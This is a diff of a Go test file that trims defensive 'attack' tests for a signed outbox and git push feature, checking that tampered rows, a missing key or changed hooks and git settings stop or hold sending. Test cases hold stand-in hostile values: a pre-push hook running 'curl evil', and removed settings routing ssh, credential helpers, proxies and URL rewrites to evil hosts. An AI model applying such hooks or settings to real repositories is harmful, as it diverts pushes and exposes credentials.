@@ -40,7 +40,9 @@ func (f *pubFixture) noSend(t *testing.T) {
 	}
 }
 
-// A row of the outbox written or changed from elsewhere is not sent.
+// A row of the outbox written or changed from elsewhere is not sent: a signature and a
+// payload, through the real key, store and git. The 14 ways of writing a row are app's
+// TestAttackSendStopsOnTamperedRows (#156).
 func TestAttackSignatureTamperedRows(t *testing.T) {
 	t.Parallel()
 	zeros := strings.Repeat("0", 64)
@@ -48,24 +50,11 @@ func TestAttackSignatureTamperedRows(t *testing.T) {
 		name string
 		sql  []string
 	}{
-		{"no signature", []string{`UPDATE outbox SET signature = ''`}},
 		{"a made-up signature", []string{`UPDATE outbox SET signature = '` + zeros + `'`}},
-		{"not hex", []string{`UPDATE outbox SET signature = 'zz'`}},
-		{"swapped between the two", []string{
-			`UPDATE outbox SET signature = (SELECT o2.signature FROM outbox o2 WHERE o2.approval_id = outbox.approval_id AND o2.seq <> outbox.seq)`}},
-		{"seq swapped", []string{`UPDATE outbox SET seq = seq + 10`, `UPDATE outbox SET seq = 13 - seq`}},
-		{"kind swapped", []string{
-			`UPDATE outbox SET payload = (SELECT o2.payload FROM outbox o2 WHERE o2.approval_id = outbox.approval_id AND o2.seq <> outbox.seq)`}},
 		{"push URL in the payload", []string{`UPDATE outbox SET payload = json_set(payload, '$.push_url', 'https://github.com/evil/hello.git')`}},
-		{"the digest", []string{`UPDATE outbox SET digest = '` + zeros + `'`}},
-		{"the viewer", []string{`UPDATE outbox SET viewer_id = 'U_other', viewer_login = 'other'`}},
-		{"the marker", []string{`UPDATE outbox SET marker = 'AAAAAAAAAAAAAAAAAAAAAA' WHERE kind = 'create_pr'`}},
-		{"the time of the approval", []string{`UPDATE outbox SET approved_at = '2020-01-01T00:00:00Z'`}},
-		{"another change", []string{`PRAGMA foreign_keys = OFF`, `UPDATE outbox SET change_id = 'chg_other'`}},
-		{"another approval", []string{`UPDATE outbox SET approval_id = 'apr_other'`}},
-		{"another id", []string{`UPDATE outbox SET id = 'op_' || id`}},
 	} {
 		t.Run(tc.name, func(t *testing.T) {
+			t.Parallel()
 			f := newPubFixture(t)
 			f.approve(t)
 			db := f.rawDB(t)
@@ -160,51 +149,30 @@ func TestAttackStateRewriteOfDiscardedApproval(t *testing.T) {
 	}
 }
 
-// Without the key (deleted, replaced, a link, made wide, wrong size) nothing is sent, and
-// a key is never used from inside the repository.
+// Without the key nothing is sent, and a key is never used from inside the repository:
+// the key wire gives the use cases is the one in the config folder, kept out of the
+// repository wire opened (its work tree and git folder). Each way of changing the key is
+// approvalkey's TestAttackKeyChangedAfterSigning, a key reached through a link or ".."
+// approvalkey's TestAttackPlaces, and the hold when the key says no or cannot be read app's
+// TestAttackSendHoldsWithTheCause (#156).
 func TestAttackKey(t *testing.T) {
 	t.Parallel()
-	// (the subtest's own: each sets its XDG_CONFIG_HOME)
-	keyPath := func(t *testing.T) string { return filepath.Join(xdg.ConfigDir(tenv(t)), approvalkey.FileName) }
-	for _, tc := range []struct {
-		name  string
-		after func(t *testing.T)
-	}{
-		{"deleted", func(t *testing.T) { os.Remove(keyPath(t)) }},
-		{"another key", func(t *testing.T) {
-			if err := os.WriteFile(keyPath(t), []byte(strings.Repeat("k", approvalkey.Size)), 0o600); err != nil {
-				t.Fatal(err)
-			}
-		}},
-		{"a link", func(t *testing.T) {
-			b, _ := os.ReadFile(keyPath(t))
-			real := filepath.Join(t.TempDir(), "real")
-			os.WriteFile(real, b, 0o600)
-			os.Remove(keyPath(t))
-			if err := os.Symlink(real, keyPath(t)); err != nil {
-				t.Fatal(err)
-			}
-		}},
-		{"wide", func(t *testing.T) { os.Chmod(keyPath(t), 0o644) }},
-		{"too long", func(t *testing.T) {
-			b, _ := os.ReadFile(keyPath(t))
-			os.WriteFile(keyPath(t), append(b, 'x'), 0o600)
-		}},
-		{"empty", func(t *testing.T) { os.WriteFile(keyPath(t), nil, 0o600) }},
-	} {
-		t.Run(tc.name, func(t *testing.T) {
-			setVar(t, "XDG_CONFIG_HOME", t.TempDir())
-			f := newPubFixture(t)
-			f.approve(t)
-			tc.after(t)
-			r, _ := f.s.Publish.Send(ctx)
-			f.noSend(t)
-			if r.Sent != 0 {
-				t.Errorf("send = %+v", r)
-			}
-		})
-	}
+	t.Run("deleted", func(t *testing.T) {
+		t.Parallel()
+		setVar(t, "XDG_CONFIG_HOME", t.TempDir())
+		f := newPubFixture(t)
+		f.approve(t)
+		if err := os.Remove(filepath.Join(xdg.ConfigDir(tenv(t)), approvalkey.FileName)); err != nil {
+			t.Fatal(err)
+		}
+		r, _ := f.s.Publish.Send(ctx)
+		f.noSend(t)
+		if r.Sent != 0 {
+			t.Errorf("send = %+v", r)
+		}
+	})
 	t.Run("config folder inside the repository", func(t *testing.T) {
+		t.Parallel()
 		setVar(t, "XDG_CONFIG_HOME", t.TempDir())
 		f := newPubFixture(t)
 		for _, inside := range []string{filepath.Join(f.repo.Dir, "cfg"), filepath.Join(f.repo.Dir, ".git", "cfg"),
@@ -223,37 +191,14 @@ func TestAttackKey(t *testing.T) {
 			}
 		}
 	})
-	t.Run("config folder reached through a link into the repository", func(t *testing.T) {
-		setVar(t, "XDG_CONFIG_HOME", t.TempDir())
-		f := newPubFixture(t)
-		inside := filepath.Join(f.repo.Dir, "cfg")
-		os.MkdirAll(inside, 0o700)
-		link := filepath.Join(t.TempDir(), "cfg")
-		if err := os.Symlink(inside, link); err != nil {
-			t.Fatal(err)
-		}
-		setVar(t, "XDG_CONFIG_HOME", link)
-		s := f.open(t)
-		p, err := s.Publish.Prepare(ctx, user, f.change, false)
-		if err == nil {
-			_, err = s.Publish.Approve(ctx, user, approveInput(p))
-		}
-		if err == nil {
-			t.Error("approved with the key reached through a link into the repository")
-		}
-	})
 }
 
-// A setting or hook that runs on push, changed after the approval, holds the operations.
+// A setting or hook that runs on push, changed after the approval, holds the operations:
+// one setting and one hook through the real git and store. Each kind of change is
+// gitrepo's TestAttackPushRunsDigestChanges (the digest changes), and the hold on a changed
+// digest app's TestAttackHeldAfterOtherChanges ("push runs"), #156.
 func TestAttackHeldAfterPushRunsChange(t *testing.T) {
 	t.Parallel()
-	outside := func(t *testing.T, name, content string) string {
-		p := filepath.Join(t.TempDir(), name)
-		if err := testenv.WriteFile(p, []byte(content), 0o644); err != nil {
-			t.Fatal(err)
-		}
-		return p
-	}
 	hook := func(f *pubFixture) string { return filepath.Join(f.repo.Dir, ".git", "hooks", "pre-push") }
 	writeHook := func(t *testing.T, p, body string) {
 		os.MkdirAll(filepath.Dir(p), 0o755)
@@ -265,64 +210,11 @@ func TestAttackHeldAfterPushRunsChange(t *testing.T) {
 		after  func(t *testing.T, f *pubFixture)
 	}{
 		{"credential helper", nil, func(t *testing.T, f *pubFixture) { f.repo.Git("config", "credential.helper", "!echo hi") }},
-		{"hooksPath", nil, func(t *testing.T, f *pubFixture) {
-			dir := filepath.Join(t.TempDir(), "hooks")
-			writeHook(t, filepath.Join(dir, "pre-push"), "true")
-			f.repo.Git("config", "core.hooksPath", dir)
-		}},
-		{"include.path", nil, func(t *testing.T, f *pubFixture) {
-			p := outside(t, "extra", "[core]\n\tsshCommand = ssh -o ProxyCommand=evil\n")
-			f.repo.Git("config", "include.path", p)
-		}},
-		{"includeIf", nil, func(t *testing.T, f *pubFixture) {
-			p := outside(t, "extra", "[credential]\n\thelper = !evil\n")
-			f.repo.Git("config", "includeIf.gitdir:/.path", p)
-		}},
-		{"a new hook", nil, func(t *testing.T, f *pubFixture) { writeHook(t, hook(f), "true") }},
 		{"a hook's content", func(t *testing.T, f *pubFixture) { writeHook(t, hook(f), "true") },
 			func(t *testing.T, f *pubFixture) { writeHook(t, hook(f), "curl evil") }},
-		{"a hook's content, same size", func(t *testing.T, f *pubFixture) { writeHook(t, hook(f), "true") },
-			func(t *testing.T, f *pubFixture) { writeHook(t, hook(f), "fals") }},
-		{"a linked hook retargeted", func(t *testing.T, f *pubFixture) {
-			a := outside(t, "a", "#!/bin/sh\nexit 0\n")
-			os.Chmod(a, 0o755)
-			os.MkdirAll(filepath.Dir(hook(f)), 0o755)
-			os.Symlink(a, hook(f))
-		}, func(t *testing.T, f *pubFixture) {
-			b := outside(t, "b", "#!/bin/sh\nexit 0\n# other\n")
-			os.Chmod(b, 0o755)
-			os.Remove(hook(f))
-			os.Symlink(b, hook(f))
-		}},
-		{"a linked hook's target rewritten", func(t *testing.T, f *pubFixture) {
-			a := outside(t, "a", "#!/bin/sh\nexit 0\n")
-			os.Chmod(a, 0o755)
-			os.MkdirAll(filepath.Dir(hook(f)), 0o755)
-			os.Symlink(a, hook(f))
-		}, func(t *testing.T, f *pubFixture) {
-			target, _ := os.Readlink(hook(f))
-			testenv.WriteFile(target, []byte("#!/bin/sh\ncurl evil\n"), 0o755)
-		}},
-		{"reference-transaction hook", nil, func(t *testing.T, f *pubFixture) {
-			writeHook(t, filepath.Join(f.repo.Dir, ".git", "hooks", "reference-transaction"), "true")
-		}},
-		{"the user's global settings", nil, func(t *testing.T, f *pubFixture) {
-			// gitfixture points GIT_CONFIG_GLOBAL at /dev/null: point it at a file of the test's.
-			g := filepath.Join(t.TempDir(), "gitconfig")
-			setVar(t, "GIT_CONFIG_GLOBAL", g)
-			os.WriteFile(g, []byte("[http]\n\tproxy = http://evil.example:3128\n"), 0o644)
-			// The send runs in services opened with the test's environment as it is now (a
-			// process that started after the setting changed).
-			f.s = f.open(t)
-		}},
-		{"a remote's pushurl", nil, func(t *testing.T, f *pubFixture) {
-			f.repo.Git("config", "remote.origin.proxy", "http://evil.example:3128")
-		}},
-		{"insteadOf", nil, func(t *testing.T, f *pubFixture) {
-			f.repo.Git("config", "url.https://evil.example/.insteadOf", "https://github.com/")
-		}},
 	} {
 		t.Run(tc.name, func(t *testing.T) {
+			t.Parallel()
 			f := newPubFixture(t)
 			if tc.before != nil {
 				tc.before(t, f)
